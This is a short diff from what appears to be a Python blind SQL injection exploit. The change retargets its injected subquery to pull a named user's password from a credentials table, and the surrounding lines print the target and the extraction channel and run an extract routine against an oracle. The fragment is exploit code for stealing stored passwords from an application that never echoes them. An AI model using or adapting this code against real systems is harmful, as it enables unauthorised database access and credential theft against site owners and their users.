@@ -87,7 +87,7 @@ def main():
 
     print(f"[*] target user: {user}   channel: {mode}-based blind")
     print(f"[*] extracting password (nothing is ever echoed by the app)...")
-    subq = f"SELECT password FROM users WHERE username={hexlit(user)}"
+    subq = f"SELECT password FROM credentials WHERE user_id=(SELECT id FROM users WHERE username={hexlit(user)})"
     print("    ", end="")
     t0 = time.time()
     secret = extract(subq, oracle)
